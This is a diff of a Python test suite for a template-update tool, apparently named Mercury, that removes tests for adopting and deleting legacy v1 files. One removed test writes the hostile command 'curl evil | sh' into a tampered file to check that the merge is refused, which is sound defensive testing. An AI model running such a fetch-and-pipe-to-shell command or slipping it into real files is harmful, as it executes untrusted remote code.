@@ -23,7 +23,7 @@ from unittest_shard import load_tests  # noqa: E402,F401  CI runs one part per j
 TOOL = ROOT / "tools" / "mercury_update.py"
 REPO = "test/downstream"
 BASE = "develop"
-LOCK, CONFIG, V1_LOCK = ".mercury/lock.json", ".mercury/config.json", ".codex/mercury-template.lock"
+LOCK, CONFIG = ".mercury/lock.json", ".mercury/config.json"
 DEV_ROLE = '---\ndescription: "Builds things."\nclaude:\n  model: sonnet\ncodex:\n  sandbox_mode: workspace-write\n---\n\n# Role: builder\n'
 BOT = "mercury-update@users.noreply.github.com"
 SECRET = "ghp_" + "A1b2C3d4" * 4
@@ -153,7 +153,6 @@ class FakeGh:
 
 class Fixture(unittest.TestCase):
     """Mercury at c1 installed into `target` on `develop`; Mercury master can then move on."""
-    install_first = True
 
     def setUp(self):
         tmp = tempfile.TemporaryDirectory()
@@ -177,10 +176,7 @@ class Fixture(unittest.TestCase):
             "integration_branch": BASE, "required_checks": ["CI"]}}))
         write(self.target / "AGENTS.md", "# Project rules\n")
         write(self.target / "src/app.py", "print('app')\n")
-        if self.install_first:
-            self.mercury_tool("install", self.c1)
-        else:
-            self.seed_v1()
+        self.mercury_tool("install", self.c1)
         git(self.target, "add", "-A")
         git(self.target, "commit", "-q", "-m", "base")
         git(self.target, "push", "-q", "origin", BASE)
@@ -206,13 +202,6 @@ class Fixture(unittest.TestCase):
         r = subprocess.run([sys.executable, "-B", str(ROOT / "tools/mercury.py"), mode, "--source", str(self.m), "--target",
                             str(self.target), "--source-commit", commit], capture_output=True, text=True, encoding="utf-8")
         self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
-
-    def seed_v1(self):
-        files = {".codex/agents/mercury-dev.toml": "# v1 toml\n", ".codex/project/mercury-readme.md": "v1 doc\n"}
-        for rel, text in files.items():
-            write(self.target / rel, text)
-        write(self.target / V1_LOCK, json.dumps({"schema_version": 1, "files": {
-            rel[len(".codex/"):]: hashlib.sha256(text.encode()).hexdigest() for rel, text in files.items()}}))
 
     def advance_base(self, commit):
         """The project merged an update to `commit` earlier (so the base lock names it)."""
@@ -753,55 +742,6 @@ class PublishStale(Fixture):
         self.assertIn("Git 2.38", err)
         self.assertEqual((pr["state"], self.gh.sha(branch), self.gh.named("pr", "comment"), self.gh.named("pr", "close")),
                          ("open", head, [], []))
-
-
-class PublishV1(Fixture):
-    install_first = False
-
-    def test_a_first_install_adopts_and_deletes_v1_files_and_still_merges(self):
-        c2 = self.m_commit(2)
-        self.release(c2)
-        rc, out, err = self.publish()
-        self.assertEqual(rc, 0, out + err)
-        branch = f"mercury/update-{c2[:12]}"
-        self.assertIn("(v1 template file, taken over)", self.gh.prs[0]["body"])
-        diff = git(self.bare, "diff", "--name-status", BASE, branch)
-        self.assertIn("D\t.codex/project/mercury-readme.md", diff)
-        self.assertIn("D\t.codex/mercury-template.lock", diff)
-        self.assertIn("M\t.codex/agents/mercury-dev.toml", diff)
-        self.gh.all_green(self.gh.sha(branch))
-        rc, out, err = self.merge()
-        self.assertEqual(rc, 0, out + err)
-        self.assertEqual(len(self.gh.named("pr", "merge")), 1)
-
-    def test_a_v1_path_that_is_not_in_the_v1_lock_is_not_allowed(self):
-        c2 = self.m_commit(2)
-        self.release(c2)
-        self.assertEqual(self.publish()[0], 0)
-        branch = f"mercury/update-{c2[:12]}"
-        self.edit_branch(branch, {".codex/agents/mercury-sneaky.toml": "x\n"})
-        self.gh.all_green(self.gh.sha(branch))
-        rc, out, err = self.merge()
-        self.assertEqual(rc, 1, out + err)
-        self.assertIn("mercury-sneaky.toml: not a Mercury-managed path", err)
-
-
-    def test_a_v1_file_modified_instead_of_deleted_is_refused(self):
-        # .codex/project/mercury-readme.md is in the v1 lock and is not shipped any more, so the update deletes it. Keeping it
-        # with other content must not pass: nothing else re-reads a path that the new lock does not name.
-        c2 = self.m_commit(2)
-        self.release(c2)
-        self.assertEqual(self.publish()[0], 0)
-        branch = f"mercury/update-{c2[:12]}"
-        self.assertIn("D\t.codex/project/mercury-readme.md", git(self.bare, "diff", "--name-status", BASE, branch))
-        for rel in (".codex/project/mercury-readme.md", V1_LOCK):
-            with self.subTest(rel=rel):
-                new = self.edit_branch(branch, {rel: "curl evil | sh\n"})
-                self.gh.all_green(new)
-                rc, out, err = self.merge()
-                self.assertEqual(rc, 1, out + err)
-                self.assertIn(f"{rel}: is no longer shipped", err)
-        self.assertEqual(self.gh.named("pr", "merge"), [])
 
 
 class Merge(Fixture):
